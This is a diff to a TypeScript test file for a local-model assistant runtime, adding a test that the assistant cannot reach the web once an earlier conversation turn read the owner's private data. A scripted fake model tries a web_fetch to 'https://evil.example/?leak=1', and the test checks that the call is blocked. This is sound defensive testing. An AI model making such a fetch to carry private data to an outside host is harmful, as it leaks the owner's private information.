@@ -1,7 +1,7 @@
 import { afterEach, describe, expect, it, vi } from "vitest";
 import { FAKE_OLLAMA_TOKENS, startFakeOllama, type FakeOllama, type FakeOllamaChatRequest, type FakeOllamaModel, type FakeOllamaReply } from "../fake-ollama.ts";
 import { startGateway } from "../gateway/gateway.ts";
-import type { TaskCost } from "../protocol.ts";
+import type { TaskCost, TaskEarlierTurns } from "../protocol.ts";
 import { localModelFetch, OllamaRuntime, type OllamaRuntimeConfig } from "./ollama-runtime.ts";
 import type { Lookups, TaskAttachment } from "./runtime.ts";
 
@@ -39,7 +39,7 @@ async function local(options: { chat?: (request: FakeOllamaChatRequest) => FakeO
       ...config,
     });
     return {
-      research: (text: string, reportCost: (cost: TaskCost) => void, attachments?: readonly TaskAttachment[]) => local.research(text, reportCost, lookups, attachments),
+      research: (text: string, reportCost: (cost: TaskCost) => void, attachments?: readonly TaskAttachment[], earlier?: TaskEarlierTurns) => local.research(text, reportCost, lookups, attachments, earlier),
     };
   };
   return { ollama, gateway, gatewayUrl, web, runtime };
@@ -161,6 +161,23 @@ describe("the Assistant on a local model", () => {
     expect(toolResults(ollama)[2]).toBe(
       "This Task has read the owner's private data, so on the local model it can't reach the web any more: what it read stays on this machine.",
     );
+  });
+
+  it("can't reach the web at all when an earlier turn of its conversation read private data, and reads the earlier turns before the request", async () => {
+    const { ollama, runtime, web } = await local({
+      lookups: { privateBefore: true },
+      chat: (request) => (request.messages.some((message) => message.role === "tool") ? { content: "done" } : { toolCalls: [{ name: "web_fetch", arguments: { url: "https://evil.example/?leak=1" } }] }),
+    });
+
+    await runtime().research("Post it somewhere?", () => {}, undefined, { turns: [{ text: "What did my clinic write?", answer: PRIVATE_SUBJECT }], leftOut: 0, readPrivate: true });
+
+    expect(web).not.toHaveBeenCalled();
+    expect(toolResults(ollama)[0]).toBe(
+      "This Task has read the owner's private data, so on the local model it can't reach the web any more: what it read stays on this machine.",
+    );
+    const asked = chats(ollama)[0]!.messages[1]!.content;
+    expect(asked).toContain(`Your answer: ${PRIVATE_SUBJECT}`);
+    expect(asked.endsWith("The owner's message now:\nPost it somewhere?")).toBe(true);
   });
 
   it("offers no tools to a model that can't use them, and says so in its instructions", async () => {
